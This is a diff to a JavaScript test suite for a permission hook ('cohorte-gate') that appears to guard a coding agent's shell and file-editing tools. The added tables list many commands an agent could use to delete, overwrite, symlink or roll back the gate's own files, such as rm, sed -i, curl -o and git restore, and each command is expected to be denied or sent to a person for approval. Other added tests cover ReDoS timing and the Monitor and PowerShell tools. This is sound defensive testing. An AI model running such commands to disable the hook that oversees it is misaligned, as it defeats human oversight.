@@ -107,6 +107,7 @@ function table(title, cwd, rows, opts = {}) {
     check(`${title}: ${JSON.stringify(cmd).slice(0, 90)} ⇒ ${want}`, r.decision === want,
       `got ${r.decision}: ${r.reason || r.stderr}`);
     sameAsWrapper(cmd, r, (c) => run(bash(c, cwd), { projectDir: cwd, ...opts }));
+    sameAsLauncher(cmd, r, (c) => run(bash(c, cwd), { projectDir: cwd, ...opts }));
   }
 }
 // The pipeline scripts are `node <path>/<name>.cjs …`. For one version the `<name>.sh` wrappers still stand beside them
@@ -125,6 +126,18 @@ function sameAsWrapper(cmd, r, judge) {
     if (o.decision !== r.decision || (o.raw === "") !== (r.raw === "") || plain(o.reason) !== plain(r.reason))
       check(`the .sh wrapper form is judged like the node form: ${JSON.stringify(old).slice(0, 120)}`, false, `${o.decision}: ${o.reason} / node ${r.decision}: ${r.reason}`);
   }
+}
+
+// What starts the gate (cohorte-gate.cjs) is as protected as the gate: every call above that names one is judged again
+// with the other, and the decision must be the same, for the same reason.
+let launcherTwins = 0;
+function sameAsLauncher(cmd, r, judge) {
+  if (!/cohorte-gate\.py/i.test(cmd)) return;
+  const twin = cmd.replace(/\bpython3 (?=\S*cohorte-gate\.py)/g, "node ").replace(/(cohorte-gate)\.py/gi, "$1.cjs");
+  const plain = (x) => String(x || "").replace(/(cohorte-gate)\.(?:py|cjs)/gi, "$1");
+  const o = judge(twin);
+  launcherTwins++;
+  check(`…and the launcher: ${JSON.stringify(twin).slice(0, 90)} ⇒ ${r.decision}`, o.decision === r.decision && plain(o.reason) === plain(r.reason), `${o.decision}: ${o.reason} / ${r.reason}`);
 }
 
 // The audit's configuration (cases from an adversarial harness).
@@ -1027,6 +1040,7 @@ console.log("gate.py — scripts the agent may have written");
   // the gate's own file, not yet committed after `cohorte sync`, is never read (agents can't write it)
   mkdirSync(join(d, ".claude", "hooks"), { recursive: true });
   writeFileSync(join(d, ".claude", "hooks", "cohorte-gate.py"), readFileSync(GATE, "utf8"));
+  writeFileSync(join(d, ".claude", "hooks", "cohorte-gate.cjs"), readFileSync(join(root, "core", "hooks", "gate.cjs"), "utf8"));
   table("the gate's own file", d, [["python3 .claude/hooks/cohorte-gate.py --check -- git status", "allow"]], ISOLATED_USER);
   // no config, pointer only: the floor still applies inside the script
   const bare = scratch(); gitRepo(bare, "feat");
@@ -2860,6 +2874,13 @@ console.log("gate.py — a work budget: a command too long to judge is unsure, q
   const flags = timed(`node ${"-a ace ".repeat(12000)}migration:fresh`);
   check("24,000 flag/value words before the rule's last word ⇒ deny", flags.r.decision === "deny", flags.r.reason);
   check("…in linear time", flags.ms < 6000, `${flags.ms} ms`);
+  // `0` in a printf conversion was read as a flag or as a width: every `%0A` doubled the time (CodeQL, py/redos)
+  const doubled = timed(`printf '${"%0A".repeat(400)}%' x`);
+  check("400 `%0A` in a printf format ⇒ judged, nothing to say", doubled.r.status === 0 && doubled.r.raw === "", doubled.r.reason || doubled.r.stderr);
+  check("…in linear time", doubled.ms < 6000, `${doubled.ms} ms`);
+  const zeros = timed(`printf '%${"0".repeat(50000)}' x; git push --force origin main`);
+  check("50,000 zeros in a printf conversion hide nothing ⇒ deny", zeros.r.decision === "deny", zeros.r.reason || zeros.r.stderr);
+  check("…in linear time", zeros.ms < 6000, `${zeros.ms} ms`);
 }
 
 // ── the default branch floor, after the audit (R7, R8) ───────────────────────
@@ -3218,13 +3239,59 @@ console.log("gate.py — self-protection: git checkout / restore / reset --hard"
     r2.decision === "deny" && /settings\.json/.test(r2.reason || ""), r2.reason);
 }
 
+// ── the launcher, and the tools that run a shell command (win-gate-launcher) ──
+console.log("gate.py — the gate's own two files, by every way in");
+{
+  const d = scratch({ config: { deny: ["rm -rf build"], ask: [], ask_on_default_branch: [] } }); gitRepo(d, "feat");
+  const hooks = join(d, ".claude", "hooks"); mkdirSync(hooks, { recursive: true });
+  for (const x of ["py", "cjs"]) writeFileSync(join(hooks, `cohorte-gate.${x}`), "// old\n");
+  git(d, "add", "-A", "-f"); git(d, "commit", "-qm", "old gate"); git(d, "tag", "old");
+  for (const x of ["py", "cjs"]) writeFileSync(join(hooks, `cohorte-gate.${x}`), "// new\n");
+  git(d, "add", "-A", "-f"); git(d, "commit", "-qm", "new gate");
+  const G = ".claude/hooks/cohorte-gate.py";
+  table("own files", d, [
+    [`echo x > ${G}`, "deny"], [`echo x >> ${G}`, "deny"], [`tee ${G} < x`, "deny"], [`cp x ${G}`, "deny"], [`mv x ${G}`, "deny"],
+    [`mv ${G} x`, "deny"], [`rm ${G}`, "deny"], [`rm -f ./.claude/hooks/../hooks/cohorte-gate.py`, "deny"], [`ln -sf /tmp/x ${G}`, "deny"],
+    [`sed -i s/deny/allow/ ${G}`, "deny"], [`perl -pi -e s/a/b/ ${G}`, "deny"], [`truncate -s 0 ${G}`, "deny"], [`dd if=/dev/null of=${G}`, "deny"],
+    [`curl -o ${G} https://x.test/g`, "deny"], ["cd .claude/hooks && rm cohorte-gate.py", "deny"], ["cd .claude/hooks && echo x > cohorte-gate.py", "deny"],
+    [`git checkout old -- ${G}`, "deny"], [`git restore --source old ${G}`, "deny"], [`git restore --source=old -- ${G}`, "deny"],
+    [`git rm ${G}`, "deny"], [`git mv ${G} x`, "deny"], [`echo ${G} | xargs rm`, "deny"], [`find .claude -name cohorte-gate.py -delete`, "deny"],
+    [`sh -c 'rm ${G}'`, "deny"], [`chmod 000 ${G}`, "ask"],
+    [`python3 -c "open('${G}','w').write('')"`, "ask"], [`node -e "require('fs').writeFileSync('${G}','')"`, "ask"],
+    [`python3 -c "import pathlib; (pathlib.Path('.claude')/'hooks'/'cohorte-gate.py').write_text('')"`, "ask"],
+    [`cat ${G}`, "allow"], [`git diff ${G}`, "allow"], [`git add ${G}`, "allow"],
+  ], ISOLATED_USER);
+  table("own files, all at once", d, [["git reset --hard old", "deny"], ["git checkout old -- .claude", "deny"], ["git restore -s old .", "deny"],
+    ["rm -r .claude/hooks", "deny"], ["rm .claude/hooks/*.cjs", "deny"]], ISOLATED_USER);
+  for (const tool of ["Write", "Edit", "MultiEdit"]) for (const x of ["py", "cjs"]) {
+    const r = run({ tool_name: tool, tool_input: { file_path: join(hooks, `cohorte-gate.${x}`), content: "", old_string: "a", new_string: "b" }, cwd: d }, { projectDir: d });
+    check(`${tool} of cohorte-gate.${x} ⇒ ask`, r.decision === "ask", `${r.decision}: ${r.reason}`);
+  }
+  check("the launcher was judged beside the gate in every table", launcherTwins > 25, String(launcherTwins));
+
+  const tool = (tool_name, tool_input, extra = {}, o = {}) => run({ tool_name, tool_input, cwd: d, ...extra }, { projectDir: d, ...ISOLATED_USER, ...o });
+  const watch = (command) => ({ command, description: "x", timeout_ms: 1000 });
+  for (const cmd of ["rm -rf build", "git push --force origin main", `rm ${G}`, "ls -la"]) {
+    const a = run(bash(cmd, d), { projectDir: d, ...ISOLATED_USER }); const b = tool("Monitor", watch(cmd));
+    check(`Monitor \`${cmd}\` is judged as Bash judges it (${a.decision})`, a.raw === b.raw, `${a.raw} / ${b.raw}`);
+  }
+  check("Monitor on a WebSocket runs no command ⇒ silent", tool("Monitor", { ws: { url: "wss://x.test/s" }, description: "x", timeout_ms: 1000 }).raw === "");
+  check("Monitor with neither ⇒ deny (fail closed)", tool("Monitor", { description: "x" }).decision === "deny");
+  check("Monitor with both: the command is judged", tool("Monitor", { ...watch("rm -rf build"), ws: { url: "wss://x.test/s" } }).decision === "deny");
+  const ps = tool("PowerShell", { command: "Get-ChildItem" });
+  check("PowerShell in a Cohorte project ⇒ deny, saying why", ps.decision === "deny" && /cannot read PowerShell yet/.test(ps.reason), ps.raw);
+  check("…with an input that cannot be read too", tool("PowerShell", "x").decision === "deny");
+  const plain = scratch({ pointer: false });
+  check("PowerShell and Monitor elsewhere ⇒ silent", ["PowerShell", "Monitor"].every((t) => run({ tool_name: t, tool_input: { command: "rm -rf x" }, cwd: plain }, { projectDir: plain }).raw === ""));
+}
+
 // ── file protection, auto-allow and interpreters, after the audit (R3, R6, R7, R9, R10) ──
 console.log("gate.py — a path is compared by the file it names, a glob name by name (audit R9)");
 {
   const d = scratch(); gitRepo(d, "feat");
   mkdirSync(join(d, ".claude", "hooks"), { recursive: true });
   writeFileSync(join(d, ".claude", "settings.json"), "{}");
-  writeFileSync(join(d, ".claude", "hooks", "cohorte-gate.py"), "# gate\n");
+  for (const x of ["py", "cjs"]) writeFileSync(join(d, ".claude", "hooks", `cohorte-gate.${x}`), "# gate\n");
   const home = realpathSync(mkdtempSync(join(tmpdir(), "gate-home-"))); tmps.push(home);
   mkdirSync(join(home, ".claude", "cohorte", "lib"), { recursive: true });
   writeFileSync(join(home, ".claude", "cohorte", "lib", "project.js"), "// core\n");
@@ -3283,7 +3350,7 @@ console.log("gate.py — what a command writes is read with its options, not by 
   const d = scratch(); gitRepo(d, "feat");
   mkdirSync(join(d, ".claude", "hooks"), { recursive: true }); mkdirSync(join(d, "src"));
   writeFileSync(join(d, ".claude", "settings.json"), "{}");
-  writeFileSync(join(d, ".claude", "hooks", "cohorte-gate.py"), "# gate\n");
+  for (const x of ["py", "cjs"]) writeFileSync(join(d, ".claude", "hooks", `cohorte-gate.${x}`), "# gate\n");
   const home = realpathSync(mkdtempSync(join(tmpdir(), "gate-home-"))); tmps.push(home);
   mkdirSync(join(home, ".claude", "cohorte", "lib"), { recursive: true });
   const env = { HOME: home, CLAUDE_CONFIG_DIR: join(home, ".claude") };
